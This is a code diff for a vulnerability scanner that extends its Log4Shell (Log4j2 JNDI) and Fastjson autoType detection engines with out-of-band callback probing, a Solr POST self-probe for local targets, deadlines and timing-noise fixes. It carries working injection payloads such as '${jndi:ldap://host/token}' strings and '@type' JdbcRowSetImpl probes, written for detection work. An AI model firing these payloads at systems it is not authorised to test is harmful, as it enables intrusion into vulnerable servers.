@@ -11,6 +11,7 @@ Log4ShellEngine / FastjsonDeserializationEngine / Struts2OGNLEngine / Spring4She
 设计原则：所有判定都基于"字节级指纹在攻击响应中出现、且在基线响应中不出现"，未命中即返回 None，控制误报。
 """
 import asyncio
+import json
 import re
 import base64
 import secrets
@@ -26,11 +27,11 @@ from vulnclaw.engines.base import (
 )
 
 # ============================================================
-# OOB 盲打共享支撑（Z2.2）
-# 引擎带内无回显时自动追加 JNDI/HTTP 外带载荷，回调即 Critical 实锤。
-# 每个 (引擎, 目标origin) 只做一次 OOB，控制开销；interactsh/dnslog 都不可用时静默跳过。
 # ============================================================
 _OOB_ATTEMPTED: Dict[str, set] = {}  # engine_name -> set(origin)
+
+# 2026-11-30 目标级自探针去重：同一 POST 端点一次扫描只探一次（对齐 _run_oob_scan 的端点粒度）。
+_SELF_PROBE_ATTEMPTED: Dict[str, set] = {}  # engine_name -> set(post_url)
 
 
 def _origin_of(url: str) -> str:
@@ -43,8 +44,7 @@ def _origin_of(url: str) -> str:
 
 
 def _run_oob_scan_key(engine_name: str, url: str) -> str:
-    # 带外盲打的去重键（端点级，见 _run_oob_scan 内注释）。
-    # 单独抽出，守卫测试可直接断言粒度而不必真的发起盲打请求。
+    # Extracted separately, guard tests can assert granularity directly without actually initiating blind request
     _u = str(url or '').split('?', 1)[0].rstrip('/')
     if not _u:
         _u = _origin_of(url)
@@ -61,6 +61,7 @@ async def _run_oob_scan(
     evidence_note: str,
     recommendation: str,
     oob_wait: int = 12,
+    deadline=None,  # 2026-11-17: orchestrator deadline (gates the 3 probe loops)
 ) -> Optional[Dict]:
     """统一 OOB 盲打：注入外带载荷 → 轮询回调 → 命中即返回 Critical finding。
 
@@ -70,12 +71,7 @@ async def _run_oob_scan(
     若 async_get 跟随重定向，目标一旦把该地址反射进 Location，扫描器自己就会去请求它，
     自产 DNS/HTTP 回调并被 token 命中，误判为 Critical 实锤。故全程 allow_redirects=False。
     """
-    # 2026-10-23（oobdedup）：去重粒度必须落到**端点**而非 origin。
-    # 原键 f"{engine_name}:{origin}" 让同一主机上**第一个**跑带外的端点独占实锤：
-    # 例 R26 中 cmdi 引擎先在 /redirect（或 /nosql）上拿到本地回环回调，
-    # key=cmdi:127.0.0.1:8090 即被占用，后续 /cmdi-blind 的带外被直接去重返回 None
-    # （coverage 记账 ran/f=0/0.02s），而离线单端点探针 0.95s 即出 Critical。
-    # 带外回调是**端点级**证据，不是主机级证据，故按去 query 后的 URL 去重。
+    # Deduplication granularity must fall on **endpoints** rather than origin.
     key = _run_oob_scan_key(engine_name, url)
     dedup = _OOB_ATTEMPTED.setdefault(engine_name, set())
     if key in dedup:
@@ -90,16 +86,11 @@ async def _run_oob_scan(
         wait_local_oob,
     )
 
-    # P0 熔断：外发被封禁（连续零回调达阈值）或通道熔断中 → 整段跳过。
-    # 不透传空等（oob_wait=12s）与注定无回连的注入请求（每个 payload 一个 HTTP）。
+    # P0 circuit breaker: External ban (zero callbacks reaching the threshold) or channel in circuit breaker → skip the entire segment.
     if is_oob_blocked(_origin_of(url)):
         logger.debug(f"[{engine_name}] OOB 熔断生效，跳过 {url} 的带外盲打")
         return None
 
-    # 本地回环模式：目标在本机/私网时（scan_runner 已按目标判定启用本地监听器，
-    # settings.oob_base_url / oob_hits_file / local_oob_ldap_base 已就绪），远端外带域
-    # 对私网目标不可达 → 改用 127.0.0.1 的 HTTP/LDAP(TCP) 监听器闭环：JNDI（ldap/rmi）
-    # 与 HTTP 型载荷都能被本机监听器捕获，DNS 型载荷本地无法回连，跳过。
     from vulnclaw.config import settings as _st
     _local_base = str(_st.oob_base_url or "").strip().rstrip("/")
     _local_ldap = local_oob_ldap_base()
@@ -110,9 +101,12 @@ async def _run_oob_scan(
         obs_tcp = f"{ldap_host}/{token}"              # -> ldap://127.0.0.1:PORT/{token}/a
         sent = 0
         for template in payload_templates:
+            # 2026-11-17 lossless early-exit: stop before the deadline, keep findings.
+            if deadline is not None and time.monotonic() >= float(deadline):
+                return None
             t_lower = template.lower()
             if "dns:" in t_lower or "getbyname" in t_lower:
-                continue  # DNS 型载荷本地无法回连
+                continue
             payload = template.replace("{OBS_HTTP}", obs_http).replace("{OBS_DNS}", obs_tcp)
             attack_url = build_attack_url(url, param, payload, parsed_query)
             try:
@@ -161,10 +155,13 @@ async def _run_oob_scan(
 
     token = probe["token"]
     obs_http = probe["url"]          # https://<token>.<domain>/
-    obs_dns = probe.get("dns") or f"{token}.{probe['domain']}"  # URL 型通道（webhook/selfhost）无 DNS 形态，make_probe 的 dns 槽已兜底成回调 URL，此处不得再按 {token}.{domain} 自拼
+    obs_dns = probe.get("dns") or f"{token}.{probe['domain']}"  # URL-type channels (webhook/selfhost) have no DNS form, make_probe's dns slot has been bottomed out as callback URL, no self-parsing as {token}.{domain} here.
     logger.debug(f"[{engine_name}] OOB 盲打 -> {obs_dns}")
 
     for template in payload_templates:
+        # 2026-11-17 lossless early-exit: stop before the deadline, keep findings.
+        if deadline is not None and time.monotonic() >= float(deadline):
+            return None
         payload = template.replace("{OBS_HTTP}", obs_http).replace("{OBS_DNS}", obs_dns)
         attack_url = build_attack_url(url, param, payload, parsed_query)
         try:
@@ -173,15 +170,14 @@ async def _run_oob_scan(
             pass
         await asyncio.sleep(0.4)
 
-    # A1.3：多协议盲打探针（LDAP/RMI/SMB/SMTP）。引擎特定 payload 已覆盖 JNDI/DNS；
-    # 这里中心化补发其余协议回调目标，目标以任一协议回连 <token>.<domain> 即被
-    # interactsh 记录（协议字段被 OOBChannel 捕获并进入 A1.4 证据链），实现多协议实锤。
-    # 防御式：并非所有 OOB 通道都支持多协议探针（如测试假通道），缺失时安全跳过。
     _proto_probes = getattr(ch, "protocol_probes", None)
     if _proto_probes is not None:
         for _proto, _cb in (_proto_probes(token) or {}).items():
+            # 2026-11-17 lossless early-exit: stop before the deadline, keep findings.
+            if deadline is not None and time.monotonic() >= float(deadline):
+                return None
             if _proto in ("dns", "http", "https"):
-                continue  # 已由 obs_dns / obs_http 覆盖
+                continue
             _probe_url = build_attack_url(url, param, _cb, parsed_query)
             try:
                 await async_get(_probe_url, session=session, timeout=settings.timeout, no_retry=True, allow_redirects=False)
@@ -196,7 +192,6 @@ async def _run_oob_scan(
     first = hits[0]
     proto = first.protocol
     ts = (first.extra or {}).get("timestamp") or first.extra.get("time") or first.time or ""
-    # Z2.4：把带外回调节点时间戳 + 可复现命令写入 evidence（报告含实锤证据）
     repro_curl = f"curl -s --max-time 5 '{obs_dns}'" if "://" in obs_dns else f"curl -s --max-time 5 'http://{obs_dns}/'"
     return enrich_finding({
         'url': url,
@@ -222,8 +217,17 @@ async def _run_oob_scan(
 
 
 # ============================================================
-# Log4ShellEngine（Log4j2 JNDI / Lookup 注入，CVE-2021-44228 系列）
 # ============================================================
+# 2026-11-30 目标级自探针：已知语义端点表（模块级常量，数据驱动）。
+# solr Admin 是 Angular SPA —— 爬虫 0 表单 0 URL 参数，check() 里带 L3 实锤
+# （宿主 LDAP 诱饵捕获 BER bindRequest）的 POST q 向量永远轮不到对应端点。
+# 表内每项: (端点模板, POST 参数名)；{core} 由 /solr/admin/cores 解析或常见名回退填充。
+_LOG4SHELL_KNOWN_ENDPOINTS: List[Tuple[str, str]] = [
+    ('/solr/{core}/select', 'q'),
+]
+_LOG4SHELL_CORE_FALLBACKS: Tuple[str, ...] = ('demo', 'collection1', 'gettingstarted')
+
+
 class Log4ShellEngine(BaseEngine):
     """Log4j2 Lookup 注入检测（基于 ${lookup} 解析值回显判定，非外带回显）
 
@@ -236,32 +240,19 @@ class Log4ShellEngine(BaseEngine):
     name = "log4shell"
     description = "Log4j2 Lookup 注入检测（${lookup} 内联解析值回显）"
 
-    # 2026-10-30（8791 R6）：时间差分阈值——JNDI payload 响应延时至少比基线多 2s
-    # 且自身 ≥2.5s 才判（靶点 2.5s 延时模拟外连；普通回环请求 <0.2s，误报余量足）。
     JNDI_TIME_DELTA_S = 2.0
     JNDI_TIME_MIN_S = 2.5
 
-    # 2026-11-08（假确认修复 · 时间差分抗噪）：旧口径是**单次采样 + 单次差分**
-    # （基线 1 次、攻击 1 次，_dt - _base_dt >= 2s 即判 Critical）⇒ 单次网络抖动
-    # 会被当成实锤。实测 testaspnet.vulnweb.com：攻击 14.02s / 基线 10.97s /
-    # 差 3.04s ⇒ 报 Critical confirm，人工复核为假确认（慢站点的抖动而已）。
-    # 新口径：基线腿与攻击腿**各采样 >= JNDI_TIME_SAMPLES 次取中位数**，且只有当
-    # 攻击样本中**至少 JNDI_TIME_MIN_HITS 次**超过「基线中位数 + JNDI_TIME_DELTA_S」
-    # 才判命中 ⇒ 一次性噪声（1/3 次超阈）不再命中，稳定延时（3/3 次超阈）仍命中。
-    # 保留旧语义里的绝对门槛：计入的样本还须 >= JNDI_TIME_MIN_S
-    # （普通回环请求 <0.2s，不可能是 JNDI 外连造成的延时）。
+    # Retain the absolute threshold in the old semantics: the included samples must still be >= JNDI_TIME_MIN_S.
+    # (Normal loopback request <0.2s, cannot be caused by JNDI external connection delay).
     JNDI_TIME_SAMPLES = 3
     JNDI_TIME_MIN_HITS = 2
 
-    # 2026-11-09（假确认修复 · 第二刀：慢站点判别力）：
-    # 多点采样只消灭「单次抖动」，消灭不了「站点本来慢、且本底抖动幅度已接近判据阈值」
-    # —— 探针实测 7.0s 基线 / 9.2s 攻击（目标根本没有 JNDI 外连）仍 3/3 超阈 ⇒
-    # Critical「时间侧信道实锤」，与 11-08 那条历史假确认同型。
-    # 物理依据：JNDI 外连延时是**固定量级**（连接超时/查询耗时），不随站点基线增长；
-    # 基线越慢，「+2s 差分」越可能只是本底噪声。故命中还须过相对门，慢/抖站点降级。
-    JNDI_TIME_MAX_BASE_S = 3.0        # 基线中位数超过此值 ⇒ 慢站点，+2s 落在噪声带内
-    JNDI_TIME_MAX_BASE_SPREAD_S = 1.5  # 基线样本极差 ≥ 此值 ⇒ 本底抖动已能伪造差分
-    JNDI_TIME_MIN_RATIO = 1.5         # 命中样本还须 ≥ 基线中位数 × 1.5（相对门）
+    # Critical 'time side-channel confirmation', similar to the historical false confirmation on 11-08.
+    # Physical basis: JNDI external connection delay is a **fixed magnitude** (connection timeout/query time), not growing with the site baseline.
+    JNDI_TIME_MAX_BASE_S = 3.0
+    JNDI_TIME_MAX_BASE_SPREAD_S = 1.5
+    JNDI_TIME_MIN_RATIO = 1.5
 
     priority_params = [
         "id", "name", "q", "user", "x", "jndi", "log", "msg", "message",
@@ -276,13 +267,141 @@ class Log4ShellEngine(BaseEngine):
         ("${env:USER}", "lookup-env.USER"),
     ]
 
-    # 每个 lookup 期望的"解析值"特征与基线排除用正则
     RESOLVERS = [
         (r"(?i)\bjava\s+version\s*[:#]?\s*\d", "${sys:java.version}"),
         (r"(?i)\bjava\s*[:#]?\s*\d", "${java:version}"),
         (r"(?i)\b(?:linux|windows|mac os|darwin|aix|solaris)\b", "${sys:os.name}"),
         (r"\b20\d{2}\b", "${date:yyyy}"),
     ]
+
+    # 目标级自探针预算：每目标最多发 SELF_PROBE_MAX_POSTS 个 POST（超出截断）。
+    SELF_PROBE_MAX_POSTS = 8
+
+    async def _probe_known_semantic_endpoints(
+        self,
+        url: str,
+        session,
+        parsed_query: str = '',
+        deadline=None,
+    ) -> Optional[Dict]:
+        """已知语义端点定向探测（目标级自探针，opt-in 语义）。
+
+        对齐 vulnspec runner._probe_no_point_self 先例：显式 opt-in（仅本地/私网
+        目标且本地 LDAP OOB 通道存在才执行）、预算受控（≤8 POST）、失败静默。
+        爬虫发现不到 POST 表单时，依据模块级端点表 _LOG4SHELL_KNOWN_ENDPOINTS
+        对 /solr/<core>/select 各发 1 次 POST（q=JNDI payload + 本地 OOB token）；
+        wait_local_oob 命中 → 产出与 POST 向量同款实锤 finding（type 标注
+        「目标级自探针」）。非本地目标或无 OOB → 立即返回 None（零新增请求）。
+        """
+        try:
+            from urllib.parse import urlsplit
+            _sp = urlsplit(url)
+            _host = (_sp.hostname or '').lower()
+        except Exception:  # noqa: BLE001 - URL 解析失败不探测
+            return None
+        if not _host:
+            return None
+        _is_local = (
+            _host in ('localhost', 'host.docker.internal')
+            or _host.startswith(('127.', '10.', '192.168.'))
+            or (
+                _host.startswith('172.')
+                and _host.split('.', 1)[-1].split('.', 1)[0].isdigit()
+                and 16 <= int(_host.split('.', 1)[-1].split('.', 1)[0]) <= 31
+            )
+        )
+        if not _is_local:
+            return None
+        from vulnclaw.core.oob_channel import (
+            wait_local_oob as _wait_local,
+            local_oob_channel as _local_chan,
+            local_oob_ldap_base as _local_ldap_base,
+        )
+        _local_ldap = _local_ldap_base()
+        if not _local_ldap:
+            return None
+        _ldaphost = _local_ldap.split('://', 1)[-1]
+        from vulnclaw.core.utils import async_get as _aget, async_post as _apost
+
+        _base = (url.split('/solr', 1)[0] if re.search(r'/solr(/|$)', _sp.path or '')
+                 else f"{_sp.scheme}://{_sp.netloc}")
+
+        async def _admin_core_names() -> List[str]:
+            """core 名优先从 /solr/admin/cores?wt=json 解析（status 对象键）；失败回退常见名。"""
+            for _admin in ('/solr/admin/cores?wt=json', '/solr/admin/cores'):
+                try:
+                    _r = await _aget(_base + _admin, session=session,
+                                     timeout=settings.timeout, no_retry=True)
+                except Exception:  # noqa: BLE001 - 单次探测失败继续回退
+                    continue
+                if _r is None:
+                    continue
+                try:
+                    _body = json.loads(_r[1] or '')
+                    _status = _body.get('status') or {}
+                    if not isinstance(_status, dict):
+                        continue
+                    _cores = _status.get('status') if isinstance(_status.get('status'), dict) else _status
+                    _names = [k for k, v in _cores.items() if isinstance(v, dict)]
+                    if _names:
+                        return _names
+                except Exception:  # noqa: BLE001 - 非 JSON 响应回退常见名
+                    continue
+            return list(_LOG4SHELL_CORE_FALLBACKS)
+
+        _candidates: List[Tuple[str, str]] = []
+        for _tpl, _pparam in _LOG4SHELL_KNOWN_ENDPOINTS:
+            if '{core}' in _tpl:
+                for _core in await _admin_core_names():
+                    _candidates.append((_base + _tpl.replace('{core}', _core), _pparam))
+            else:
+                _candidates.append((_base + _tpl, _pparam))
+        if not _candidates:
+            return None
+        _dedup = _SELF_PROBE_ATTEMPTED.setdefault(self.name, set())
+        _fresh = [(u, p) for (u, p) in _candidates if u not in _dedup]
+        if not _fresh:
+            return None
+        for _post_url, _pparam in _fresh[:self.SELF_PROBE_MAX_POSTS]:
+            _dedup.add(_post_url)
+            if deadline is not None and time.monotonic() >= float(deadline):
+                break
+            _ptoken = secrets.token_hex(8)
+            _pj = '${jndi:ldap://' + _ldaphost + '/' + _ptoken + '}'
+            try:
+                await _apost(_post_url, data={_pparam: _pj}, session=session,
+                             timeout=settings.timeout, no_retry=True)
+            except Exception:  # noqa: BLE001 - 单端点故障不阻断其余候选
+                continue
+            if await _wait_local(_ptoken, timeout=12):
+                _chan = _local_chan(_ptoken) or 'ldap'
+                return enrich_finding({
+                    'url': _post_url,
+                    'parameter': _pparam,
+                    'payload': _pj,
+                    'type': 'Log4j2 JNDI 注入(POST form 目标级自探针·本地回环实锤)',
+                    'severity': 'Critical',
+                    'engine_confidence': '高',
+                    'confidence': 'high',
+                    'probe_source': 'target-self-probe',
+                    'evidence': (
+                        f'目标级自探针：POST 已知语义端点 {_post_url} 注入 JNDI 后本机 '
+                        f'LDAP/TCP 监听器收到回连（token={_ptoken}，{_local_ldap}）'
+                        f'—— log4j2 真实解析 Lookup 并出站（L3）。该端点此前因爬虫'
+                        f'发现不到 POST 表单而轮不到 POST 向量。复现：POST {_post_url} '
+                        f'data={_pparam}={_pj}'
+                    ),
+                    'oob_evidence': {
+                        'ts': time.strftime('%Y-%m-%dT%H:%M:%S'),
+                        'channel': _chan,
+                        'token': _ptoken,
+                        'detail': _local_ldap + '/' + _ptoken,
+                        'reproduce': f'POST {_post_url} data={_pparam}={_pj}',
+                    },
+                    'recommendation': '升级 Log4j2 至 2.17.1+，禁用 JNDI Lookup，或设置 log4j2.formatMsgNoLookups=true',
+                })
+        return None
+
 
     async def check(
         self,
@@ -296,24 +415,12 @@ class Log4ShellEngine(BaseEngine):
         normal_text = self.get_normal_text(normal_resp) or ""
         overload_patterns = [re.compile(rx) for rx, _ in self.RESOLVERS]
 
-        # 2026-10-30（8791 R6）：JNDI 注入的**时间差分线**——无回显靶点（如
-        # poc_meta_lab /api/log：jndi 触发 2.5s 延时模拟外连，body 恒
-        # {"logged": true}）唯一带内信号是响应延时。带内 5 条 lookup 回显线不覆盖、
-        # OOB 线本地无回调通道 ⇒ 补时间基线差分：jndi payload 响应延时 − 基线延时
-        # ≥ JNDI_TIME_DELTA_S 且自身绝对延时也达标 ⇒ 判定。
-        # 2026-10-31（评测器基线口径）：基线必须是**干净 URL**。调用方传进来的 url
-        # 可能已带注入 payload（如 ?msg=jndi:ldap://... ），若直接拿它取基线，基线自身
-        # 也吃满靶点的 JNDI 延时（≈2.5s），与攻击腿的 _dt 相消 ⇒ 时间差分恒不成立。
-        # 把待测参数的值换成 benign 值再计时，才是同一端点的"无注入"基准。
+        # note archived during the English-only comment cleanup; the original Chinese text is kept in the cleanup change log
         _deadline = kwargs.get('deadline')
         try:
             _base_url = build_attack_url(url, param, "1", parsed_query) if param else url
-        except Exception:  # noqa: BLE001 - URL 构造失败退回原 URL，计时基准腿仍可跑
+        except Exception:  # noqa: BLE001 - URL construction failure rolls back to the original URL, the timing benchmark can still run.
             _base_url = url
-        # 2026-11-08（假确认修复 · 时间差分抗噪）：基线腿改**多次采样取中位数**。
-        # 旧口径只采 1 次 ⇒ 那一次的网络抖动会直接变成"延时差"，把噪声当实锤
-        # （实测 testaspnet.vulnweb.com：3.04s 差分 ⇒ Critical confirm，复核为假确认）。
-        # 采样不足 JNDI_TIME_SAMPLES 次 ⇒ 判据无法成立 ⇒ 整条时间线不走（fail-closed）。
         _base_samples: List[float] = []
         for _bi in range(self.JNDI_TIME_SAMPLES):
             if _deadline and time.monotonic() >= _deadline:
@@ -322,7 +429,7 @@ class Log4ShellEngine(BaseEngine):
                 _t0 = time.monotonic()
                 _base = await async_get(_base_url, session=session, timeout=settings.timeout, no_retry=True)
                 _base_dt = time.monotonic() - _t0
-            except Exception:  # noqa: BLE001 - T15: 容错路径，单次基线失败只丢一个样本
+            except Exception:  # noqa: BLE001 - T15: Fault-tolerant path, a single baseline failure only loses one sample.
                 continue
             if _base is None:
                 continue
@@ -330,26 +437,27 @@ class Log4ShellEngine(BaseEngine):
         _base_median = statistics.median(_base_samples) if _base_samples else 0.0
         _base_spread = (max(_base_samples) - min(_base_samples)) if _base_samples else 0.0
         _jndi_threshold = _base_median + self.JNDI_TIME_DELTA_S
-        # 判别力闸（见类常量注释）：慢站点 / 高抖动站点上时间差分不具判别力。
         _timing_discriminative = (
             _base_median <= self.JNDI_TIME_MAX_BASE_S
             and _base_spread < self.JNDI_TIME_MAX_BASE_SPREAD_S
         )
 
         for payload, desc in self.payloads:
+            # 2026-11-16 lossless early-exit: stop before the deadline, keep confirmed findings.
+            if _deadline is not None and time.monotonic() >= float(_deadline):
+                break
             attack_url = build_attack_url(url, param, payload, parsed_query)
             try:
                 resp = await async_get(attack_url, session=session, timeout=settings.timeout, no_retry=True)
                 if resp is None:
                     continue
                 status, text = resp[0], resp[1] or ""
-            except Exception as e:  # noqa: BLE001 - T15: 容错路径，单点异常不得中断主流程
+            except Exception as e:  # noqa: BLE001 - T15: Fault-tolerant path, a single point of exception must not interrupt the main process.
                 self.log_debug(f"Log4Shell 检测异常 {param}: {e}")
                 continue
 
             if not isinstance(text, str) or not text:
                 continue
-            # 字面量仍被原样回显 -> lookup 未被服务端解析，不算命中
             if payload in text:
                 continue
 
@@ -357,8 +465,6 @@ class Log4ShellEngine(BaseEngine):
                 if pl != payload:
                     continue
                 if rxo.search(text) and not rxo.search(normal_text):
-                    # weak7 来源闸门（层1）：CDN 错误页含 "Java version"/年份/os 名
-                    # 会误中解析值正则（层2 负基线已在上方用 normal_text 完成）
                     _fw_headers = resp[2] if isinstance(resp, tuple) and len(resp) >= 3 else None
                     try:
                         from vulnclaw.core.response_origin import classify_origin as _fw_origin_fn
@@ -392,17 +498,64 @@ class Log4ShellEngine(BaseEngine):
                         'recommendation': '升级 Log4j2 至 2.17.1+，禁用 JNDI Lookup，或设置 log4j2.formatMsgNoLookups=true',
                     }
                     return enrich_finding(finding)
-        # 2026-10-30（8791 R6）：时间差分判定——${jndi:*} 字面 payload 的响应延时
-        # 显著高于基线（靶点对 jndi 触发 2.5s 延时模拟外连）⇒ 无回显环境的时间侧信道。
+
+        # 2026-11-29 solr:8.11.0 容器实测（L3：LDAP BER bindRequest ×2 捕获）：
+        # POST form 的 q 参数是 solr 真实 JNDI 载体——GET q= 会被 Lucene
+        # SyntaxError 字面量回显（不进 log4j message，无 Lookup），POST 同参
+        # 请求会进入 S.Request INFO 日志消息 => jndi 被求值并外连。
+        try:
+            from vulnclaw.core.utils import async_post as _apost
+            from vulnclaw.core.oob_channel import (
+                wait_local_oob as _wait_local,
+                local_oob_channel as _local_chan,
+                local_oob_ldap_base as _local_ldap_base,
+                local_oob_hits_file as _local_hits_file,
+            )
+            _local_ldap = _local_ldap_base()
+            _hits_file = _local_hits_file()
+            if _local_ldap and _hits_file:
+                _post_url = (build_attack_url(url, param, '1', parsed_query)
+                             if param else url)
+                _ptoken = secrets.token_hex(8)
+                _ldaphost = _local_ldap.split('://', 1)[-1]
+                _pj = '${jndi:ldap://' + _ldaphost + '/' + _ptoken + '}'
+                _pdata = {param or 'q': _pj}
+                try:
+                    await _apost(_post_url, data=_pdata, session=session,
+                                 timeout=settings.timeout, no_retry=True)
+                except Exception:  # noqa: BLE001
+                    pass
+                if await _wait_local(_ptoken, timeout=12):
+                    _chan = _local_chan(_ptoken) or 'ldap'
+                    return enrich_finding({
+                        'url': _post_url,
+                        'parameter': param,
+                        'payload': _pj,
+                        'type': 'Log4j2 JNDI 注入(POST form 本地回环实锤)',
+                        'severity': 'Critical',
+                        'engine_confidence': '高',
+                        'confidence': 'high',
+                        'evidence': (
+                            f'POST form 注入 JNDI 后本机 LDAP/TCP 监听器收到回连'
+                            f'（token={_ptoken}，{_local_ldap}）—— log4j2 真实解析 Lookup'
+                            f'并出站（L3）。复现：POST {_post_url} data={param}={_pj}'
+                        ),
+                        'oob_evidence': {
+                            'ts': time.strftime('%Y-%m-%dT%H:%M:%S'),
+                            'channel': _chan,
+                            'token': _ptoken,
+                            'detail': _local_ldap + '/' + _ptoken,
+                            'reproduce': f'POST {_post_url} data={param}={_pj}',
+                        },
+                        'recommendation': '升级 Log4j2 至 2.17.1+，禁用 JNDI Lookup，或设置 log4j2.formatMsgNoLookups=true',
+                    })
+        except Exception as _post_err:  # noqa: BLE001 - POST 线故障不阻断主流程
+            self.log_debug(f'Log4Shell POST 向量异常: {_post_err}')
         _jndi_time_payloads = [
             ("${jndi:ldap://127.0.0.1:1389/x}", "jndi-ldap 延时探测"),
             ("${jndi:dns://127.0.0.1/x}", "jndi-dns 延时探测"),
         ]
         for _jp, _jd in _jndi_time_payloads:
-            # 2026-11-09（假确认修复 · 补漏）：基线腿采样不足 JNDI_TIME_SAMPLES 次时，
-            # 中位数会退化成那唯一一次采样 —— 这正是 3.04s 噪声被当成实锤的病灶
-            # （旧代码只要 1 个基线样本就放行）。样本不足 ⇒ 差分基准不可信 ⇒ 时间差分线
-            # 整体不成立（fail-closed）：不做判定，把结论交回 OOB 线，绝不拿单样本当基线。
             if len(_base_samples) < self.JNDI_TIME_SAMPLES:
                 self.log_debug(
                     f"Log4Shell 时间差分线跳过：基线仅采到 {len(_base_samples)}/"
@@ -410,8 +563,6 @@ class Log4ShellEngine(BaseEngine):
                 )
                 break
             _attack = build_attack_url(url, param, _jp, parsed_query)
-            # 2026-11-08（假确认修复）：攻击腿同样**多次采样**（旧口径只采 1 次 ⇒
-            # 慢站点上的一次抖动就能凑出"延时差 ≥ 2s"）。
             _atk_samples: List[float] = []
             _last_status = 0
             for _ai in range(self.JNDI_TIME_SAMPLES):
@@ -421,7 +572,7 @@ class Log4ShellEngine(BaseEngine):
                     _t0 = time.monotonic()
                     _resp = await async_get(_attack, session=session, timeout=settings.timeout, no_retry=True)
                     _dt = time.monotonic() - _t0
-                except Exception:  # noqa: BLE001 - T15: 容错路径，单点异常不中断
+                except Exception:  # noqa: BLE001 - T15: Fault-tolerant path, single-point exceptions do not interrupt
                     continue
                 if _resp is None:
                     continue
@@ -430,10 +581,7 @@ class Log4ShellEngine(BaseEngine):
             if len(_atk_samples) < self.JNDI_TIME_SAMPLES:
                 continue
             _atk_median = statistics.median(_atk_samples)
-            # 判据：攻击样本中至少 JNDI_TIME_MIN_HITS 次同时满足
-            # ① 超过「基线中位数 + 绝对阈值」 ② ≥ 绝对门槛 ③ ≥ 基线中位数 × 相对门
-            # ③ 是 2026-11-09 补的：绝对 +2s 在慢站点上恒真（7.0s→9.2s 并非 JNDI），
-            # 必须同时要求「相对基线显著变慢」才有判别力。
+            # A 'relative baseline significantly slower' must be required for discriminability.
             _base_floor = max(_base_median, 1e-3)
             _hits = [
                 d for d in _atk_samples
@@ -443,8 +591,6 @@ class Log4ShellEngine(BaseEngine):
             ]
             if len(_hits) < self.JNDI_TIME_MIN_HITS:
                 continue
-            # 慢/抖站点：不声称 Critical。结论交回 OOB 线，此处只留 Info + needs_manual，
-            # 把「时间差分无判别力」这件事显式写进证据，而不是把噪声包装成实锤。
             if not _timing_discriminative:
                 _base_txt_i = "、".join(f"{d:.2f}s" for d in _base_samples)
                 _atk_txt_i = "、".join(f"{d:.2f}s" for d in _atk_samples)
@@ -489,8 +635,7 @@ class Log4ShellEngine(BaseEngine):
                 'status_code': _last_status,
                 'recommendation': '升级 Log4j2 至 2.17.1+，禁用 JNDI Lookup，或设置 log4j2.formatMsgNoLookups=true',
             })
-        # Z2.2：带内无回显 → JNDI 外带盲打（DNS/LDAP 回调即实锤）
-        return await _run_oob_scan(
+        _oob_hit = await _run_oob_scan(
             engine_name=self.name, url=url, param=param, parsed_query=parsed_query, session=session,
             payload_templates=[
                 "${jndi:dns://{OBS_DNS}}",
@@ -505,12 +650,18 @@ class Log4ShellEngine(BaseEngine):
             type_label='Log4j2 JNDI 注入',
             evidence_note='注入 ${jndi:*}（含 WAF 绕过变体）后命中 OOB（触发服务端 JNDI 查询）',
             recommendation='升级 Log4j2 至 2.17.1+，禁用 JNDI Lookup',
+        deadline=kwargs.get('deadline'),
+)
+        if _oob_hit:
+            return _oob_hit
+        # 2026-11-30 目标级自探针：GET 向量全部落空后的兜底（opt-in：仅本地/私网
+        # 目标且本地 LDAP OOB 通道存在；预算 ≤8 POST；失败静默；非本地目标零新增请求）。
+        return await self._probe_known_semantic_endpoints(
+            url, session, parsed_query=parsed_query, deadline=kwargs.get('deadline'),
         )
-        return None
 
 
 # ============================================================
-# FastjsonDeserializationEngine（autoType 反序列化）
 # ============================================================
 class FastjsonDeserializationEngine(BaseEngine):
     """Fastjson autoType 反序列化探测（报错回显指纹）
@@ -536,14 +687,124 @@ class FastjsonDeserializationEngine(BaseEngine):
         ('{"@type":"com.sun.rowset.JdbcRowSetImpl"}', "autoType-JdbcRowSet"),
     ]
 
-    # 2026-11-08（同一事故族）：原表含 `unexpected token` / `syntax error` /
-    # `parseexception` —— 任意 JSON 解析器（含 Python requests 的报错页、
-    # 前端 JS 控制台）都会吐这三个词。实测 `HTTP 400: Unexpected token } in
-    # JSON at position 3` 被判 Critical。只保留 Fastjson 专有特征。
+    # 2026-11-08 (same accident group): Original table contains `unexpected token` / `syntax error` /
+    # `parseexception` —— Any JSON parser (including the error page of Python requests',
+    # `JSON at position 3` is judged as Critical. Only retain Fastjson's proprietary features.
     FASTJSON_ERROR_PATTERNS = [
         "fastjson", "com.alibaba.fastjson", "jsonexception",
         "autotype", "org.apache.commons.", "typeexception",
     ]
+
+    # 2026-11-30 POST body 自探针（对齐 Log4ShellEngine._probe_known_semantic_endpoints 形态）：
+    # 仅本地/私网目标 opt-in；预算 ≤4 POST；进程内去重（同端点一次进程只探一次）；失败静默；
+    # 非本地目标零新增请求。容器无出网时 OOB 无法确认，故不冒充 RCE。
+    POST_PROBE_ENDPOINTS = ('/json', '/')
+    POST_PROBE_MAX_POSTS = 4
+    POST_PROBE_PAYLOAD = {
+        '@type': 'java.lang.AutoCloseable',
+        '@val': 'x',
+    }
+
+    @staticmethod
+    def _post_probe_is_local(url: str) -> bool:
+        try:
+            from urllib.parse import urlsplit
+            _host = (urlsplit(url).hostname or '').lower()
+        except Exception:  # noqa: BLE001 - URL 解析失败不探测
+            return False
+        if not _host:
+            return False
+        if _host in ('localhost', 'host.docker.internal'):
+            return True
+        if _host.startswith(('127.', '10.', '192.168.')):
+            return True
+        if _host.startswith('172.'):
+            try:
+                _second = int(_host.split('.', 1)[-1].split('.', 1)[0])
+            except ValueError:
+                return False
+            return 16 <= _second <= 31
+        return False
+
+    async def _probe_post_body(
+        self,
+        url: str,
+        session,
+        deadline=None,
+    ) -> Optional[Dict]:
+        """POST body JSON 向量自探针（目标级，opt-in 语义）。
+
+        对齐 Log4ShellEngine._probe_known_semantic_endpoints 先例：显式 opt-in
+        （仅本地/私网目标）、预算受控（≤4 POST）、进程内去重、失败静默。候选端点
+        先 POST 无害 JSON 探端点（404 → 跳过），存在则 POST @type 探针 payload；
+        响应命中报错指纹 → finding（engine_confidence 保守：报错指纹证明 fastjson
+        autoType 解析在处理，容器无出网时无法确认 JNDI 链，不冒充 RCE）。
+        """
+        if not self._post_probe_is_local(url):
+            return None
+        try:
+            from urllib.parse import urlsplit
+            _sp = urlsplit(url)
+            _base = f"{_sp.scheme}://{_sp.netloc}"
+        except Exception:  # noqa: BLE001 - URL 解析失败不探测
+            return None
